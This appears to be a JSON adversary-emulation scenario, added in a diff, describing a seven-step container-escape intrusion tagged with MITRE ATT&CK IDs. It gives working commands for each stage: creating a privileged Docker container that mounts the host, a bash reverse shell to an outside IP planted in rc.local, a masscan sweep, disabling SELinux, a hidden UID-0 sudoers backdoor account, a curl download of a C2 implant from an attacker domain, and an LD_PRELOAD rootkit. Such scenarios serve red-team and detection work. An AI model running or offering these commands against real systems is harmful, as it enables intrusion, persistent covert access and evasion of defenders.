@@ -1,0 +1,120 @@
+{
+  "scenario_name": "APT Infrastructure Takeover via Container Escape",
+  "description": "An APT group compromises an exposed container management API, escapes to the host Linux system, installs a persistent rootkit, performs network-wide reconnaissance, and stages for long-term covert access.",
+  "steps": [
+    {
+      "step": 1,
+      "tactic": "Initial Access",
+      "description": "Exploit an unauthenticated Docker API exposed on the internet to create a privileged container that mounts the host filesystem.",
+      "technique": "T1190 - Exploit Public-Facing Application",
+      "parameters": {
+        "target": "http://203.0.113.50:2375/v1.41/containers/create",
+        "tool": "curl",
+        "vulnerability": "Unauthenticated Docker Remote API (port 2375)",
+        "container_config": {
+          "Image": "alpine",
+          "HostConfig": {
+            "Binds": [
+              "/:/host"
+            ],
+            "Privileged": true
+          }
+        },
+        "mount_target": "/host (full host filesystem read-write)"
+      }
+    },
+    {
+      "step": 2,
+      "tactic": "Execution",
+      "description": "Achieve host OS code execution by writing a reverse shell payload to an RC init script through the mounted host filesystem.",
+      "technique": "T1059.004 - Unix Shell",
+      "parameters": {
+        "method": "write reverse shell to /host/etc/rc.local via mounted filesystem",
+        "payload": "bash -i >& /dev/tcp/185.220.101.10/9001 0>&1",
+        "written_path": "/host/etc/rc.local",
+        "trigger": "host system reboot or manual invocation of rc.local"
+      }
+    },
+    {
+      "step": 3,
+      "tactic": "Discovery",
+      "description": "Perform internal network scanning from the compromised host to map reachable services including databases, AD controllers, and Kubernetes APIs.",
+      "technique": "T1018 - Remote System Discovery",
+      "parameters": {
+        "tool": "masscan",
+        "command": "masscan -p22,80,443,445,1433,3306,8080,8443 10.0.0.0/8 --rate=1000",
+        "target_range": "10.0.0.0/8",
+        "discovered_hosts": [
+          "10.0.1.5 (AD Domain Controller)",
+          "10.0.2.10 (MySQL DB server)",
+          "10.0.3.1 (Kubernetes API server)"
+        ]
+      }
+    },
+    {
+      "step": 4,
+      "tactic": "Privilege Escalation",
+      "description": "Load a custom malicious kernel module to obtain ring-0 privileges and disable kernel security enforcement mechanisms.",
+      "technique": "T1547.006 - Kernel Modules and Extensions",
+      "parameters": {
+        "module_name": "xfrm_algo_compat.ko",
+        "command": "insmod /tmp/xfrm_algo_compat.ko",
+        "capabilities": [
+          "disable SELinux/AppArmor enforcement",
+          "grant root to arbitrary UID",
+          "hide module from lsmod output"
+        ],
+        "selinux_disable": "echo 0 > /sys/fs/selinux/enforce"
+      }
+    },
+    {
+      "step": 5,
+      "tactic": "Persistence",
+      "description": "Create a hidden local backdoor account with UID 0 and add it to sudoers to ensure persistent administrative access independent of other footholds.",
+      "technique": "T1136.001 - Local Account",
+      "parameters": {
+        "command": "useradd -M -s /bin/bash -u 0 -o sysnetd",
+        "backdoor_user": "sysnetd",
+        "uid": 0,
+        "sudoers_entry": "sysnetd ALL=(ALL) NOPASSWD:ALL",
+        "sudoers_file": "/etc/sudoers.d/sysnetd",
+        "shell": "/bin/bash"
+      }
+    },
+    {
+      "step": 6,
+      "tactic": "Command and Control",
+      "description": "Download and deploy a full-featured C2 implant using HTTPS with domain fronting to blend beacon traffic with legitimate CDN requests.",
+      "technique": "T1105 - Ingress Tool Transfer",
+      "parameters": {
+        "command": "curl -s -o /usr/lib/systemd/.netd https://c2.attacker.io/payload/netd && chmod +x /usr/lib/systemd/.netd",
+        "payload_url": "https://c2.attacker.io/payload/netd",
+        "drop_path": "/usr/lib/systemd/.netd",
+        "c2_protocol": "HTTPS with domain fronting via CDN",
+        "beacon_interval": "300 seconds with randomized jitter"
+      }
+    },
+    {
+      "step": 7,
+      "tactic": "Defense Evasion",
+      "description": "Install a userland rootkit via LD_PRELOAD to hide malicious files, network connections, and processes from standard administrative and security tools.",
+      "technique": "T1014 - Rootkit",
+      "parameters": {
+        "rootkit_type": "LD_PRELOAD userland rootkit",
+        "install_command": "echo '/usr/lib/libpthread_helper.so' >> /etc/ld.so.preload",
+        "hidden_artifacts": [
+          "PID of C2 implant process",
+          "outbound connection to c2.attacker.io:443",
+          "file /usr/lib/systemd/.netd",
+          "backdoor user sysnetd from /etc/passwd output"
+        ],
+        "hooked_syscalls": [
+          "readdir()",
+          "read()",
+          "tcp4_seq_show()",
+          "getdents64()"
+        ]
+      }
+    }
+  ]
+}
